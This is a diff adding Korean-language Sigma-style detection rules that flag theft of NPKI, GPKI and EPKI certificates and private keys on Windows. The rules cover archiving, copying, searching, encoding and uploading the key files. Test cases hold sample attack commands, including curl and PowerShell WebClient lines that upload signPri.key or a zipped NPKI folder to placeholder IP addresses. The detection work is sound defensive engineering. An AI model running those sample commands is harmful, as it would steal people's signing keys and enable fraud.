@@ -1,0 +1,232 @@
+# 공동인증서(구 공인인증서, NPKI)·행정전자서명(GPKI)·교육기관(EPKI) 인증서 탈취 규칙
+# 기본 저장 위치: C:\Users\<사용자>\AppData\LocalLow\NPKI\<인증기관>\USER\<인증서>\signCert.der / signPri.key
+# 이동식 디스크: <드라이브>:\NPKI\ ...   GPKI: C:\GPKI\Certificate\class1\*_sig.key / *_env.key
+area: network-korea
+x_cert: &cert ['\NPKI', 'signPri.key', 'signCert.der', '\GPKI\', '\EPKI\', '_sig.key', '_env.key']
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.credential_access, attack.t1552.004, sels.korea]
+rules:
+  - key: npki-archived-with-archiver
+    title: 공동인증서(NPKI) 폴더를 압축 프로그램으로 묶음
+    description: 7-Zip·WinRAR·반디집 등으로 NPKI 인증서 폴더를 압축했다. 인터넷뱅킹용 인증서와 개인키를 통째로 빼돌리기 전 단계로, 인증서 탈취 악성코드의 대표 행위다.
+    level: high
+    tags: [attack.collection, attack.t1560.001]
+    falsepositives: [사용자가 PC 교체를 위해 인증서를 직접 백업하는 경우 (보통 인증서 관리 화면의 내보내기를 씀)]
+    detection:
+      sel_img:
+        - Image|endswith: ['\7z.exe', '\7za.exe', '\7zr.exe', '\7zG.exe', '\rar.exe', '\WinRAR.exe', '\bz.exe', '\Bandizip.exe', '\tar.exe', '\makecab.exe']
+        - OriginalFileName: [7z.exe, 7za.exe, WinRAR.exe, rar.exe, bsdtar, makecab.exe]
+      sel_path: {CommandLine|contains: ['\NPKI', 'signPri.key']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\7za.exe', CommandLine: '7za.exe a -pqwer C:\Users\Public\n.zip C:\Users\kim\AppData\LocalLow\NPKI'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\7-Zip\7z.exe', CommandLine: '7z.exe a D:\backup\문서.zip C:\Users\kim\Documents\견적서'}}
+
+  - key: npki-compress-archive-powershell
+    title: PowerShell 로 공동인증서(NPKI) 폴더를 압축함
+    description: PowerShell 의 Compress-Archive 나 .NET ZipFile 로 NPKI 폴더를 압축했다. 별도 압축 프로그램 없이 인증서를 묶어 유출하려는 수법이다.
+    level: high
+    tags: [attack.collection, attack.t1560.001, attack.execution, attack.t1059.001]
+    falsepositives: [알려진 오탐 거의 없음]
+    detection:
+      sel_cmd:
+        CommandLine|contains: ['Compress-Archive', 'ZipFile', 'CreateFromDirectory']
+      sel_path: {CommandLine|contains: ['\NPKI', 'signPri.key']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Compress-Archive -Path $env:USERPROFILE\AppData\LocalLow\NPKI -DestinationPath $env:TEMP\c.zip'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Compress-Archive -Path D:\공유\영업 -DestinationPath D:\backup\영업.zip'}}
+
+  - key: npki-copied-by-command
+    title: 명령어(copy·xcopy·robocopy)로 공동인증서(NPKI) 폴더를 복사함
+    description: 명령 프롬프트 복사 도구로 NPKI 인증서 폴더나 개인키 파일(signPri.key)을 다른 곳으로 옮겼다. 일반 사용자는 인증서 관리 프로그램으로 복사하므로, 스크립트에 의한 탈취일 수 있다.
+    level: medium
+    tags: [attack.collection, attack.t1005]
+    falsepositives: [IT 담당자가 PC 교체 시 인증서를 일괄 이전하는 경우]
+    detection:
+      sel_cmd:
+        - CommandLine|contains: ['copy ', 'xcopy', 'robocopy', 'Copy-Item', 'move ', 'Move-Item', 'cpi ']
+      sel_path: {CommandLine|contains: ['\NPKI', 'signPri.key']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c xcopy /s /e /y "%USERPROFILE%\AppData\LocalLow\NPKI" C:\ProgramData\temp\n\'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c xcopy /s /e /y D:\공유\영업 E:\백업\영업'}}
+
+  - key: npki-uploaded-with-curl
+    title: 공동인증서 파일을 curl 로 외부에 업로드함
+    description: curl 의 파일 업로드 옵션으로 NPKI 인증서·개인키 또는 그 압축 파일을 전송했다. 인증서 유출이 실제로 일어나고 있는 정황이다.
+    level: critical
+    tags: [attack.exfiltration, attack.t1048.003, attack.t1567]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_img:
+        - Image|endswith: '\curl.exe'
+        - OriginalFileName: curl.exe
+      sel_upload:
+        CommandLine|contains: [' -F ', ' -T ', '--form', '--upload-file', '--data-binary', ' -d @']
+      sel_path: {CommandLine|contains: *cert}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -F "f=@C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signPri.key" http://203.0.113.150/u.php'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -F "f=@C:\Users\kim\Documents\report.pdf" https://upload.example.com/'}}
+
+  - key: npki-exfil-other-tools
+    title: 공동인증서 파일을 파일 전송 도구(rclone·ftp·scp 등)로 보냄
+    description: rclone·pscp·scp·ftp·bitsadmin 업로드 같은 전송 도구의 명령줄에 인증서 경로가 들어 있다. 인증서를 외부 저장소로 빼내는 정황이다.
+    level: critical
+    tags: [attack.exfiltration, attack.t1048, attack.t1567.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_img:
+        Image|endswith: ['\rclone.exe', '\pscp.exe', '\scp.exe', '\ftp.exe', '\WinSCP.com', '\WinSCP.exe', '\bitsadmin.exe', '\sftp.exe']
+      sel_path: {CommandLine|contains: *cert}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\rclone.exe', CommandLine: 'rclone.exe copy C:\Users\kim\AppData\LocalLow\NPKI remote:bk'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\rclone.exe', CommandLine: 'rclone.exe copy D:\공유 remote:bk'}}
+
+  - key: npki-searched-for-cert-files
+    title: 공동인증서·개인키 파일을 찾는 검색 명령이 실행됨
+    description: dir /s, where /r, Get-ChildItem -Recurse 등으로 NPKI 폴더나 signPri.key·GPKI 개인키 파일을 찾았다. 인증서를 훔치기 전 위치를 파악하는 단계다.
+    level: medium
+    tags: [attack.discovery, attack.t1083]
+    falsepositives: [IT 담당자의 인증서 현황 점검 스크립트]
+    detection:
+      sel_cmd:
+        - CommandLine|contains|all: ['dir ', '/s']
+        - CommandLine|contains|all: ['where ', '/r']
+        - CommandLine|contains: ['Get-ChildItem', 'gci ', 'ls -r', 'findstr']
+      sel_path:
+        CommandLine|contains: ['NPKI', 'signPri', 'signCert', '_sig.key', '_env.key', 'GPKI']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c dir /s /b C:\Users\*signPri.key'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell gci -Recurse D:\ -Filter *_sig.key'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c dir /s /b D:\공유\*.hwp'}}
+
+  - key: npki-removable-drive-copy
+    title: 이동식 디스크의 NPKI 인증서 폴더를 복사·압축함
+    description: USB 같은 다른 드라이브의 \NPKI 폴더가 복사·압축 명령에 쓰였다. USB 에 보관한 인증서를 꽂는 순간 몰래 복사해 가는 악성코드의 수법이다.
+    level: high
+    tags: [attack.collection, attack.t1025]
+    falsepositives: [사용자가 직접 USB 인증서를 백업하는 경우]
+    detection:
+      sel_path:
+        CommandLine|re: '(?i)\b[D-Z]:\\NPKI'
+      sel_cmd:
+        CommandLine|contains: ['copy', 'Copy-Item', 'robocopy', ' a ', 'Compress-Archive', 'move']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c xcopy E:\NPKI C:\Users\Public\Libraries\u\ /s /y'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c xcopy C:\Users\kim\Documents E:\백업\ /s /y'}}
+
+  - key: npki-key-file-created-outside-store
+    title: 인증서 개인키 파일(signPri.key)이 인증서 저장소 밖에 생성됨
+    description: signPri.key·signCert.der 또는 GPKI 개인키 파일이 NPKI·GPKI 폴더가 아닌 곳(Temp·Public 등)에 만들어졌다. 인증서를 수집해 유출할 준비를 하는 정황이다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.collection, attack.t1005]
+    falsepositives: [사용자가 인증서 관리 프로그램으로 다른 위치에 내보내기 한 경우]
+    detection:
+      sel_name:
+        TargetFilename|endswith: ['\signPri.key', '\signCert.der', '\kmPri.key', '\kmCert.der', '_sig.key', '_env.key']
+      filter_store:
+        TargetFilename|contains: ['\NPKI\', '\GPKI\', '\EPKI\']
+      condition: sel_name and not filter_store
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', TargetFilename: 'C:\Users\Public\Libraries\c1\signPri.key'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', TargetFilename: 'C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signPri.key'}}
+
+  - key: npki-key-written-by-script-process
+    title: 스크립트·명령 도구가 인증서 저장소(NPKI·GPKI)에 파일을 씀
+    description: cmd·PowerShell·스크립트 실행기가 NPKI·GPKI 폴더 안에 파일을 만들었다. 정상적인 인증서 발급·갱신은 브라우저와 보안 프로그램이 하므로, 인증서 바꿔치기나 수집 도구의 흔적일 수 있다.
+    level: medium
+    logsource: {product: windows, category: file_event}
+    tags: [attack.collection, attack.t1005]
+    falsepositives: [IT 담당자의 인증서 일괄 이전 스크립트]
+    detection:
+      sel_path:
+        TargetFilename|contains: ['\NPKI\', '\GPKI\', '\EPKI\']
+      sel_img:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\robocopy.exe', '\xcopy.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', TargetFilename: 'C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signCert.der'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', TargetFilename: 'C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signCert.der'}}
+
+  - key: npki-key-accessed-by-script-security-audit
+    title: 스크립트·명령 도구가 인증서 개인키 파일을 열어 봄 (파일 감사 4663)
+    description: 파일 감사가 설정된 인증서 개인키(signPri.key·GPKI 키)를 cmd·PowerShell·스크립트 실행기가 읽었다. 정상적인 전자서명은 브라우저·보안 프로그램이 하므로 탈취 시도일 가능성이 높다.
+    level: high
+    logsource: {product: windows, service: security}
+    tags: [attack.collection, attack.t1005]
+    falsepositives: [인증서 백업 스크립트]
+    detection:
+      sel_eid: {EventID: 4663}
+      sel_obj:
+        ObjectName|endswith: ['\signPri.key', '\kmPri.key', '_sig.key', '_env.key']
+      sel_proc:
+        ProcessName|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\7z.exe', '\7za.exe', '\rar.exe', '\curl.exe', '\robocopy.exe', '\xcopy.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4663, Channel: security, Data: {SubjectUserName: kim, ObjectName: 'C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signPri.key', ProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', AccessMask: '0x1'}}
+      nomatch:
+        - win: {EventID: 4663, Channel: security, Data: {SubjectUserName: kim, ObjectName: 'C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signPri.key', ProcessName: 'C:\Program Files\Google\Chrome\Application\chrome.exe', AccessMask: '0x1'}}
+
+  - key: npki-key-encoded-certutil
+    title: certutil 로 인증서 개인키 파일을 인코딩함
+    description: certutil -encode 로 signPri.key 등 개인키 파일을 텍스트(Base64)로 바꿨다. 탐지를 피해 키를 문자열로 빼돌리려는 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.exfiltration, attack.t1048]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_img:
+        - Image|endswith: '\certutil.exe'
+        - OriginalFileName: CertUtil.exe
+      sel_enc: {CommandLine|contains: ['-encode', '/encode', '-encodehex']}
+      sel_path: {CommandLine|contains: *cert}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -encode C:\Users\kim\AppData\LocalLow\NPKI\yessign\USER\cn=kim\signPri.key C:\Users\Public\k.txt'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -encode C:\work\logo.png C:\work\logo.b64'}}
+
+  - key: npki-powershell-script-collects-certs
+    title: PowerShell 스크립트가 공동인증서(NPKI)를 수집·전송함
+    description: PowerShell 스크립트 블록 안에서 NPKI 경로와 함께 압축·업로드·Base64 변환 동작이 보인다. 인증서 탈취 스크립트의 전형적인 모습이다.
+    level: high
+    logsource: {product: windows, category: ps_script}
+    tags: [attack.collection, attack.t1560, attack.exfiltration, attack.t1041]
+    falsepositives: [IT 담당자의 인증서 이전 스크립트]
+    detection:
+      sel_path:
+        ScriptBlockText|contains: ['LocalLow\NPKI', 'signPri.key', '\GPKI\']
+      sel_act:
+        ScriptBlockText|contains: ['Compress-Archive', 'ZipFile', 'UploadFile', 'UploadData', 'Invoke-WebRequest', 'Invoke-RestMethod', 'ToBase64String', 'WebClient', 'Net.Sockets']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$p="$env:USERPROFILE\AppData\LocalLow\NPKI"; Compress-Archive $p $env:TEMP\n.zip; (New-Object Net.WebClient).UploadFile("http://203.0.113.151/u", "$env:TEMP\n.zip")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-ChildItem -Path ''D:\공유\영업'' -Recurse -Filter *.hwp | Measure-Object'}}
